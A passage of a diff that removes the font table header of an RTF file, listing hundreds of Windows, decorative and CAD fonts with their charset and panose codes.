@@ -1,2284 +1,2163 @@
-{\rtf1\ansi\ansicpg1252\uc1 \deff0\deflang1033\deflangfe1031{\fonttbl{\f0\froman\fcharset0\fprq2{\*\panose 02020603050405020304}Times New Roman;}{\f1\fswiss\fcharset0\fprq2{\*\panose 020b0604020202020204}Arial;}
-{\f2\fmodern\fcharset0\fprq1{\*\panose 02070309020205020404}Courier New;}{\f3\froman\fcharset2\fprq2{\*\panose 05050102010706020507}Symbol;}{\f4\froman\fcharset0\fprq2{\*\panose 00000000000000000000}Times;}
-{\f5\fswiss\fcharset0\fprq2{\*\panose 00000000000000000000}Helvetica;}{\f6\fmodern\fcharset0\fprq1{\*\panose 00000000000000000000}Courier;}{\f7\fswiss\fcharset0\fprq2{\*\panose 00000000000000000000}Geneva;}
-{\f8\froman\fcharset0\fprq2{\*\panose 00000000000000000000}Tms Rmn;}{\f9\fswiss\fcharset0\fprq2{\*\panose 00000000000000000000}Helv;}{\f10\froman\fcharset0\fprq2{\*\panose 00000000000000000000}MS Serif;}
-{\f11\fswiss\fcharset0\fprq2{\*\panose 00000000000000000000}MS Sans Serif;}{\f12\froman\fcharset0\fprq2{\*\panose 00000000000000000000}New York;}{\f13\fswiss\fcharset0\fprq2{\*\panose 00000000000000000000}System;}
-{\f14\fnil\fcharset2\fprq2{\*\panose 05000000000000000000}Wingdings;}{\f15\fswiss\fcharset0\fprq2{\*\panose 020b0604030504040204}Tahoma;}{\f16\fnil\fcharset0\fprq0{\*\panose 00000000000000000000}Courier Neu;}
-{\f17\fmodern\fcharset0\fprq1{\*\panose 00000000000000000000}Fixedsys;}{\f18\fmodern\fcharset255\fprq1{\*\panose 00000000000000000000}Terminal;}{\f19\fswiss\fcharset0\fprq2{\*\panose 00000000000000000000}Small Fonts;}
-{\f20\fnil\fcharset2\fprq2{\*\panose 00000000000000000000}Marlett;}{\f21\fmodern\fcharset0\fprq1{\*\panose 020b0609040504020204}Lucida Console;}{\f22\fswiss\fcharset0\fprq2{\*\panose 020b0a04020102020204}Arial Black;}
-{\f23\fscript\fcharset0\fprq2{\*\panose 030f0702030302020204}Comic Sans MS;}{\f24\fswiss\fcharset0\fprq2{\*\panose 020b0806030902050204}Impact;}{\f25\fswiss\fcharset0\fprq2{\*\panose 020b0604030504040204}Verdana;}
-{\f26\froman\fcharset2\fprq2{\*\panose 05030102010509060703}Webdings;}{\f27\fswiss\fcharset0\fprq2{\*\panose 020b0506030101010103}Abadi MT Condensed;}{\f28\froman\fcharset2\fprq2{\*\panose 05020102010507070707}Wingdings 2;}
-{\f29\froman\fcharset2\fprq2{\*\panose 05040102010807070707}Wingdings 3;}{\f30\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}AntiChrist SuperstarSW;}{\f31\fswiss\fcharset0\fprq2{\*\panose 020b0603050302020204}Alien;}
-{\f32\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Astigama Tizm;}{\f33\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}AvQest;}{\f34\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Bastarda;}
-{\f35\froman\fcharset0\fprq2{\*\panose 02050604050505020204}Bookman Old Style;}{\f36\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Barrakuda;}{\f37\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}EctoBlaster;}
-{\f38\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Electroharmonix;}{\f39\froman\fcharset0\fprq2{\*\panose 02027200000000000000}Elzevier-Caps;}{\f40\fswiss\fcharset0\fprq2{\*\panose 020b0600000000000000}Encounter;}
-{\f41\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Gawain;}{\f42\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Hackers;}{\f43\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Hardcore;}
-{\f44\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Incantation;}{\f45\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Indigo Joker;}{\f46\fswiss\fcharset0\fprq2{\*\panose 020b0700000000000000}InvisibleKiller;}
-{\f47\fdecor\fcharset0\fprq2{\*\panose 04030805030802020c03}Layaway;}{\f48\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Lockergnome;}{\f49\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Mage 1999;}
-{\f50\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Mage;}{\f51\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Magehunter;}{\f52\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}MANIC;}
-{\f53\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Music Hall;}{\f54\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Ogilvie;}{\f55\fswiss\fcharset2\fprq2{\*\panose 020b0603050302020204}Refluxed;}
-{\f56\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Seaweed Fire AOE;}{\f57\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Seeds;}{\f58\fswiss\fcharset0\fprq2{\*\panose 020b0500000000000000}Shredded;}
-{\f59\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Singothic;}{\f60\fswiss\fcharset0\fprq2{\*\panose 020b0603050302020204}Smash;}{\f61\fswiss\fcharset0\fprq2{\*\panose 020b0603050302020204}Smegalomania;}
-{\f62\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}SolsticeOfSuffering;}{\f63\fswiss\fcharset0\fprq2{\*\panose 020b0603050302020204}Teenick;}{\f64\fswiss\fcharset0\fprq2{\*\panose 020b0603050302020204}Wacko;}
-{\f65\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}1979;}{\f66\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Avalon Quest;}{\f67\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Bad Films;}
-{\f68\fswiss\fcharset0\fprq2{\*\panose 020b0807020203060204}BankGothic Md BT;}{\f69\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}BrockScript;}{\f70\fnil\fcharset2\fprq2{\*\panose 00000400000000000000}ChaseCallasSH;}
-{\f71\fswiss\fcharset0\fprq2{\*\panose 020e0705020206020404}Copperplate Gothic Bold;}{\f72\fswiss\fcharset0\fprq2{\*\panose 020e0507020206020404}Copperplate Gothic Light;}{\f73\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Daniela;}
-{\f74\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Dungeon;}{\f75\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Electrolite;}{\f76\fnil\fcharset0\fprq2{\*\panose 00000300000000000000}Exocet;}
-{\f77\fdecor\fcharset0\fprq2{\*\panose 04040505050a02020702}Harrington;}{\f78\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}KellyAnnGothic;}{\f79\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}KlingonBlade;}
-{\f80\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Kringle;}{\f81\fscript\fcharset0\fprq2{\*\panose 03010604040201010104}Lucida Casual;}{\f82\fdecor\fcharset0\fprq2{\*\panose 040b0500000000000000}Lynx;}
-{\f83\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Burton's Nightmare;}{\f84\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Oldchristmas;}{\f85\froman\fcharset2\fprq2{\*\panose 05020000000000000000}Ruritania;}
-{\f86\fscript\fcharset0\fprq2{\*\panose 03020702040507090a04}Amazone BT;}{\f87\fdecor\fcharset0\fprq2{\*\panose 04040805060302020703}VictorianD;}{\f88\fscript\fcharset0\fprq2{\*\panose 03010101010101010101}VivaldiD;}
-{\f89\fscript\fcharset0\fprq2{\*\panose 03020602050506090804}Vivaldi;}{\f90\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Altenburg\'99;}{\f91\fdecor\fcharset0\fprq2{\*\panose 040b0500000000000000}Andros;}
-{\f92\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Arabian;}{\f93\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Aurabesh;}{\f94\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Babylon5;}
-{\f95\fswiss\fcharset0\fprq2{\*\panose 020b0500000000000000}Borg-9;}{\f96\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Boulder;}{\f97\fmodern\fcharset0\fprq1{\*\panose 00000009000000000000}Brass Monkey;}
-{\f98\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Brooklyn Kid;}{\f99\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Bubble;}{\f100\fswiss\fcharset0\fprq2{\*\panose 020b0600000000000000}BulletHolz;}
-{\f101\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Cadeaulx\'99;}{\f102\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Capacitor;}{\f103\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Jamiro;}
-{\f104\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Jerk;}{\f105\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Kelmscott;}{\f106\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}King Arthur;}
-{\f107\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}King Richard;}{\f108\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Oak;}{\f109\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Paganini;}
-{\f110\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Plastic Bag;}{\f111\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Prakrta;}{\f112\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}QUAKE;}
-{\f113\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Roar;}{\f114\fswiss\fcharset0\fprq2{\*\panose 020b0603050302020204}Star Vader;}{\f115\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Tape Loop;}
-{\f116\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Tejaratchi;}{\f117\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Terminator Two;}{\f118\fnil\fcharset0\fprq2{\*\panose 00000900000000000000}The Aeroplane Flies High;}
-{\f119\fswiss\fcharset0\fprq2{\*\panose 020b0a00000000000000}Ultraworld;}{\f120\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}UnciaDis;}{\f121\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Unicorn;}
-{\f122\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Univox;}{\f123\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Untitled 2;}{\f124\fswiss\fcharset0\fprq2{\*\panose 020b0607030502060204}V-Dub;}
-{\f125\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}W.J. Pearce 213;}{\f126\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Warlock;}{\f127\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Yazata\'99;}
-{\f128\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Yellow Dog;}{\f129\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}YellowSubmarine;}{\f130\fswiss\fcharset0\fprq2{\*\panose 020b0603050302020204}Zapped;}
-{\f131\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}ZeroDegrees;}{\f132\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}ZeroHour;}{\f133\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Angioma AOE;}
-{\f134\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Anklepants;}{\f135\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Baphomet\'99;}{\f136\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Battlestar;}
-{\f137\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Bazaronite;}{\f138\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Beckett;}{\f139\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Biometric Joe;}
-{\f140\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}BlackAdderII;}{\f141\froman\fcharset0\fprq2{\*\panose 02020603050405020304}BLACK KNIGHT;}{\f142\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Blockhead;}
-{\f143\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}BloodFeast;}{\f144\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Blood Of Dracula;}{\f145\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Bloody;}
-{\f146\fswiss\fcharset0\fprq2{\*\panose 020b0603050302020204}boards;}{\f147\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Braeside Lumberboy;}{\f148\fdecor\fcharset0\fprq2{\*\panose 04000500000000000000}Bridgnorth;}
-{\f149\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}BrideOfTheMonster;}{\f150\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Brocaine Decade;}{\f151\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}BrotherMan;}
-{\f152\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}BudNull;}{\f153\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Burnstown Dam;}{\f154\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Diamond Gothic;}
-{\f155\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Bureau;}{\f156\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}DavysRibbons;}{\f157\fswiss\fcharset0\fprq2{\*\panose 020b0500000000000000}Deathhead KeltCaps;}
-{\f158\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Decaying;}{\f159\fnil\fcharset0\fprq2{\*\panose 00000000000000000000}Delusion;}{\f160\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Demon;}
-{\f161\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Densmore;}{\f162\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}DirtyBaker'sDozen;}{\f163\fmodern\fcharset128\fprq1{\*\panose 020b0609070205080204}MS Gothic;}
-{\f164\fswiss\fcharset0\fprq2{\*\panose 020b0706040902060204}Haettenschweiler;}{\f165\fswiss\fcharset0\fprq2{\*\panose 020b0506020202030204}Arial Narrow;}{\f166\fnil\fcharset2\fprq2{\*\panose 01010601010101010101}Monotype Sorts;}
-{\f167\froman\fcharset0\fprq2{\*\panose 02020404030301010803}Garamond;}{\f168\fnil\fcharset2\fprq2{\*\panose 05000000000000000000}MS Outlook;}{\f169\froman\fcharset2\fprq2{\*\panose 05050102010706020507}Bookshelf Symbol 3;}
-{\f170\fswiss\fcharset2\fprq2{\*\panose 050b0604020202020204}Bookshelf Symbol 4;}{\f171\fnil\fcharset2\fprq2{\*\panose 05010101010101010101}Bookshelf Symbol 5;}{\f172\fswiss\fcharset0\fprq2{\*\panose 020f0704030504030204}Arial Rounded MT Bold;}
-{\f173\froman\fcharset0\fprq2{\*\panose 02040602050305030304}Book Antiqua;}{\f174\fscript\fcharset0\fprq2{\*\panose 03060802040406070304}Brush Script MT;}{\f175\fswiss\fcharset0\fprq2{\*\panose 020b0502020202020204}Century Gothic;}
-{\f176\froman\fcharset0\fprq2{\*\panose 02040604050505020304}Century Schoolbook;}{\f177\froman\fcharset0\fprq2{\*\panose 02040502050405020303}Georgia;}{\f178\fswiss\fcharset0\fprq2{\*\panose 020b0603020202020204}Trebuchet MS;}
-{\f179\fswiss\fcharset0\fprq2{\*\panose 020b0607020203060204}BankGothic Lt BT;}{\f180\fnil\fcharset2\fprq2{\*\panose 00000400000000000000}CityBlueprint;}{\f181\froman\fcharset2\fprq2{\*\panose 05020102010206080802}CommercialPi BT;}
-{\f182\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Complex;}{\f183\fscript\fcharset0\fprq2{\*\panose 03030803040807090c04}CommercialScript BT;}{\f184\froman\fcharset0\fprq2{\*\panose 02020603060505020304}Dutch801 Rm BT;}
-{\f185\fnil\fcharset2\fprq2{\*\panose 00000400000000000000}CountryBlueprint;}{\f186\fswiss\fcharset0\fprq2{\*\panose 020e0402020206020304}Stylus BT;}{\f187\fnil\fcharset2\fprq2{\*\panose 00000400000000000000}Romantic;}
-{\f188\fnil\fcharset0\fprq2{\*\panose 02000400000000000000}RomanS;}{\f189\fnil\fcharset2\fprq2{\*\panose 00000400000000000000}SansSerif;}{\f190\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}ScriptC;}
-{\f191\fnil\fcharset2\fprq2{\*\panose 00000400000000000000}PanRoman;}{\f192\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Simplex;}{\f193\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Proxy 2;}
-{\f194\fnil\fcharset2\fprq2{\*\panose 00000400000000000000}SuperFrench;}{\f195\fswiss\fcharset0\fprq2{\*\panose 020b0504020202020204}Swis721 BT;}{\f196\fdecor\fcharset0\fprq2{\*\panose 04020705020b03040203}Swis721 BdOul BT;}
-{\f197\fswiss\fcharset0\fprq2{\*\panose 020b0506020202030204}Swis721 Cn BT;}{\f198\fdecor\fcharset0\fprq2{\*\panose 04020704030b03040203}Swis721 BdCnOul BT;}{\f199\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}ScriptS;}
-{\f200\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}ISOCT;}{\f201\froman\fcharset0\fprq2{\*\panose 02020903060505020304}Dutch801 XBd BT;}{\f202\fnil\fcharset2\fprq2{\*\panose 00000400000000000000}EuroRoman;}
-{\f203\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}GDT;}{\f204\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}GothicI;}{\f205\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}ISOCP;}
-{\f206\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}ISOCP3;}{\f207\fswiss\fcharset0\fprq2{\*\panose 020b0406020202030204}Swis721 LtCn BT;}{\f208\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}ISOCT2;}
-{\f209\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}ISOCT3;}{\f210\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Italic;}{\f211\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}ItalicC;}
-{\f212\fmodern\fcharset0\fprq1{\*\panose 020b0609020202020204}Monospac821 BT;}{\f213\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Monotxt;}{\f214\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Proxy 1;}
-{\f215\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}ISOCP2;}{\f216\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Proxy 7;}{\f217\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}RomanD;}
-{\f218\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}RomanT;}{\f219\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Syastro;}{\f220\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Symap;}
-{\f221\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Symath;}{\f222\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Symeteo;}{\f223\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Symusic;}
-{\f224\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Proxy 3;}{\f225\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Proxy 4;}{\f226\fswiss\fcharset0\fprq2{\*\panose 020b0806030502040204}Swis721 BlkCn BT;}
-{\f227\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Proxy 6;}{\f228\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}GreekS;}{\f229\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Proxy 8;}
-{\f230\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Proxy 9;}{\f231\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Proxy 5;}{\f232\fnil\fcharset2\fprq2{\*\panose 00000400000000000000}TechnicBold;}
-{\f233\fswiss\fcharset0\fprq2{\*\panose 020b0605020202020204}Swis721 Ex BT;}{\f234\fswiss\fcharset0\fprq2{\*\panose 020b0907040502030204}Swis721 BlkEx BT;}{\f235\fswiss\fcharset0\fprq2{\*\panose 020b0505020202020204}Swis721 LtEx BT;}
-{\f236\fswiss\fcharset0\fprq2{\*\panose 020b0904030502020204}Swis721 Blk BT;}{\f237\fdecor\fcharset0\fprq2{\*\panose 04020905030b03040203}Swis721 BlkOul BT;}{\f238\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}RomanC;}
-{\f239\fswiss\fcharset0\fprq2{\*\panose 020b0403020202020204}Swis721 Lt BT;}{\f240\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}ItalicT;}{\f241\fnil\fcharset2\fprq2{\*\panose 00000400000000000000}TechnicLite;}
-{\f242\fnil\fcharset2\fprq2{\*\panose 00000400000000000000}Technic;}{\f243\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}Txt;}{\f244\froman\fcharset2\fprq2{\*\panose 05050102010205020602}UniversalMath1 BT;}
-{\f245\fdecor\fcharset0\fprq2{\*\panose 04020906050602070202}Vineta BT;}{\f246\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}GothicE;}{\f247\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}GothicG;}
-{\f248\fnil\fcharset0\fprq2{\*\panose 00000400000000000000}GreekC;}{\f249\fmodern\fcharset0\fprq1{\*\panose 020b0609020202020204}ISOCTEUR;}{\f250\fswiss\fcharset0\fprq2{\*\panose 020b0604020202020204}ISOCPEUR;}{\f251\fdecor\fcharset0\fprq2 LcdD;}
-{\f252\froman\fcharset238\fprq2 Times New Roman CE;}{\f253\froman\fcharset204\fprq2 Times New Roman Cyr;}{\f255\froman\fcharset161\fprq2 Times New Roman Greek;}{\f256\froman\fcharset162\fprq2 Times New Roman Tur;}
-{\f257\froman\fcharset186\fprq2 Times New Roman Baltic;}{\f258\fswiss\fcharset238\fprq2 Arial CE;}{\f259\fswiss\fcharset204\fprq2 Arial Cyr;}{\f261\fswiss\fcharset161\fprq2 Arial Greek;}{\f262\fswiss\fcharset162\fprq2 Arial Tur;}
-{\f263\fswiss\fcharset186\fprq2 Arial Baltic;}{\f264\fmodern\fcharset238\fprq1 Courier New CE;}{\f265\fmodern\fcharset204\fprq1 Courier New Cyr;}{\f267\fmodern\fcharset161\fprq1 Courier New Greek;}{\f268\fmodern\fcharset162\fprq1 Courier New Tur;}
-{\f269\fmodern\fcharset186\fprq1 Courier New Baltic;}{\f342\fswiss\fcharset238\fprq2 Tahoma CE;}{\f343\fswiss\fcharset204\fprq2 Tahoma Cyr;}{\f345\fswiss\fcharset161\fprq2 Tahoma Greek;}{\f346\fswiss\fcharset162\fprq2 Tahoma Tur;}
-{\f347\fswiss\fcharset186\fprq2 Tahoma Baltic;}{\f378\fmodern\fcharset238\fprq1 Lucida Console CE;}{\f379\fmodern\fcharset204\fprq1 Lucida Console Cyr;}{\f381\fmodern\fcharset161\fprq1 Lucida Console Greek;}
-{\f382\fmodern\fcharset162\fprq1 Lucida Console Tur;}{\f384\fswiss\fcharset238\fprq2 Arial Black CE;}{\f385\fswiss\fcharset204\fprq2 Arial Black Cyr;}{\f387\fswiss\fcharset161\fprq2 Arial Black Greek;}{\f388\fswiss\fcharset162\fprq2 Arial Black Tur;}
-{\f389\fswiss\fcharset186\fprq2 Arial Black Baltic;}{\f390\fscript\fcharset238\fprq2 Comic Sans MS CE;}{\f391\fscript\fcharset204\fprq2 Comic Sans MS Cyr;}{\f393\fscript\fcharset161\fprq2 Comic Sans MS Greek;}
-{\f394\fscript\fcharset162\fprq2 Comic Sans MS Tur;}{\f395\fscript\fcharset186\fprq2 Comic Sans MS Baltic;}{\f396\fswiss\fcharset238\fprq2 Impact CE;}{\f397\fswiss\fcharset204\fprq2 Impact Cyr;}{\f399\fswiss\fcharset161\fprq2 Impact Greek;}
-{\f400\fswiss\fcharset162\fprq2 Impact Tur;}{\f401\fswiss\fcharset186\fprq2 Impact Baltic;}{\f402\fswiss\fcharset238\fprq2 Verdana CE;}{\f403\fswiss\fcharset204\fprq2 Verdana Cyr;}{\f405\fswiss\fcharset161\fprq2 Verdana Greek;}
-{\f406\fswiss\fcharset162\fprq2 Verdana Tur;}{\f407\fswiss\fcharset186\fprq2 Verdana Baltic;}{\f462\froman\fcharset238\fprq2 Bookman Old Style CE;}{\f463\froman\fcharset204\fprq2 Bookman Old Style Cyr;}
-{\f465\froman\fcharset161\fprq2 Bookman Old Style Greek;}{\f466\froman\fcharset162\fprq2 Bookman Old Style Tur;}{\f467\froman\fcharset186\fprq2 Bookman Old Style Baltic;}{\f664\fswiss\fcharset162\fprq2 BankGothic Md BT Tur;}
-{\f738\fscript\fcharset238\fprq2 Lucida Casual CE;}{\f742\fscript\fcharset162\fprq2 Lucida Casual Tur;}{\f772\fscript\fcharset162\fprq2 Amazone BT Tur;}{\f778\fdecor\fcharset162\fprq2 VictorianD Tur;}{\f784\fscript\fcharset162\fprq2 VivaldiD Tur;}
-{\f816\fnil\fcharset238\fprq2 Babylon5 CE;}{\f820\fnil\fcharset162\fprq2 Babylon5 Tur;}{\f916\fnil\fcharset162\fprq2 Plastic Bag Tur;}{\f954\fnil\fcharset238\fprq2 Terminator Two CE;}{\f958\fnil\fcharset162\fprq2 Terminator Two Tur;}
-{\f960\fnil\fcharset238\fprq2 The Aeroplane Flies High CE;}{\f961\fnil\fcharset204\fprq2 The Aeroplane Flies High Cyr;}{\f963\fnil\fcharset161\fprq2 The Aeroplane Flies High Greek;}{\f964\fnil\fcharset162\fprq2 The Aeroplane Flies High Tur;}
-{\f972\fnil\fcharset238\fprq2 UnciaDis CE;}{\f976\fnil\fcharset162\fprq2 UnciaDis Tur;}{\f1092\fnil\fcharset238\fprq2 BlackAdderII CE;}{\f1096\fnil\fcharset162\fprq2 BlackAdderII Tur;}{\f1242\fswiss\fcharset238\fprq2 Arial Narrow CE;}
-{\f1243\fswiss\fcharset204\fprq2 Arial Narrow Cyr;}{\f1245\fswiss\fcharset161\fprq2 Arial Narrow Greek;}{\f1246\fswiss\fcharset162\fprq2 Arial Narrow Tur;}{\f1247\fswiss\fcharset186\fprq2 Arial Narrow Baltic;}{\f1254\froman\fcharset238\fprq2 Garamond CE;}
-{\f1255\froman\fcharset204\fprq2 Garamond Cyr;}{\f1257\froman\fcharset161\fprq2 Garamond Greek;}{\f1258\froman\fcharset162\fprq2 Garamond Tur;}{\f1259\froman\fcharset186\fprq2 Garamond Baltic;}{\f1320\fswiss\fcharset238\fprq2 Trebuchet MS CE;}
-{\f1324\fswiss\fcharset162\fprq2 Trebuchet MS Tur;}{\f1330\fswiss\fcharset162\fprq2 BankGothic Lt BT Tur;}{\f1344\fnil\fcharset238\fprq2 Complex CE;}{\f1354\fscript\fcharset162\fprq2 CommercialScript BT Tur;}
-{\f1360\froman\fcharset162\fprq2 Dutch801 Rm BT Tur;}{\f1372\fswiss\fcharset162\fprq2 Stylus BT Tur;}{\f1380\fnil\fcharset238\fprq2 RomanS CE;}{\f1381\fnil\fcharset204\fprq2 RomanS Cyr;}{\f1383\fnil\fcharset161\fprq2 RomanS Greek;}
-{\f1384\fnil\fcharset162\fprq2 RomanS Tur;}{\f1385\fnil\fcharset186\fprq2 RomanS Baltic;}{\f1392\fnil\fcharset238\fprq2 ScriptC CE;}{\f1404\fnil\fcharset238\fprq2 Simplex CE;}{\f1426\fswiss\fcharset162\fprq2 Swis721 BT Tur;}
-{\f1432\fdecor\fcharset162\fprq2 Swis721 BdOul BT Tur;}{\f1438\fswiss\fcharset162\fprq2 Swis721 Cn BT Tur;}{\f1444\fdecor\fcharset162\fprq2 Swis721 BdCnOul BT Tur;}{\f1446\fnil\fcharset238\fprq2 ScriptS CE;}
-{\f1462\froman\fcharset162\fprq2 Dutch801 XBd BT Tur;}{\f1476\fnil\fcharset238\fprq2 GothicI CE;}{\f1498\fswiss\fcharset162\fprq2 Swis721 LtCn BT Tur;}{\f1512\fnil\fcharset238\fprq2 Italic CE;}{\f1518\fnil\fcharset238\fprq2 ItalicC CE;}
-{\f1528\fmodern\fcharset162\fprq1 Monospac821 BT Tur;}{\f1530\fnil\fcharset238\fprq2 Monotxt CE;}{\f1560\fnil\fcharset238\fprq2 RomanT CE;}{\f1612\fswiss\fcharset162\fprq2 Swis721 BlkCn BT Tur;}{\f1654\fswiss\fcharset162\fprq2 Swis721 Ex BT Tur;}
-{\f1660\fswiss\fcharset162\fprq2 Swis721 BlkEx BT Tur;}{\f1666\fswiss\fcharset162\fprq2 Swis721 LtEx BT Tur;}{\f1672\fswiss\fcharset162\fprq2 Swis721 Blk BT Tur;}{\f1678\fdecor\fcharset162\fprq2 Swis721 BlkOul BT Tur;}
-{\f1680\fnil\fcharset238\fprq2 RomanC CE;}{\f1690\fswiss\fcharset162\fprq2 Swis721 Lt BT Tur;}{\f1692\fnil\fcharset238\fprq2 ItalicT CE;}{\f1710\fnil\fcharset238\fprq2 Txt CE;}{\f1726\fdecor\fcharset162\fprq2 Vineta BT Tur;}
-{\f1728\fnil\fcharset238\fprq2 GothicE CE;}{\f1746\fmodern\fcharset238\fprq1 ISOCTEUR CE;}{\f1747\fmodern\fcharset204\fprq1 ISOCTEUR Cyr;}{\f1749\fmodern\fcharset161\fprq1 ISOCTEUR Greek;}{\f1750\fmodern\fcharset162\fprq1 ISOCTEUR Tur;}
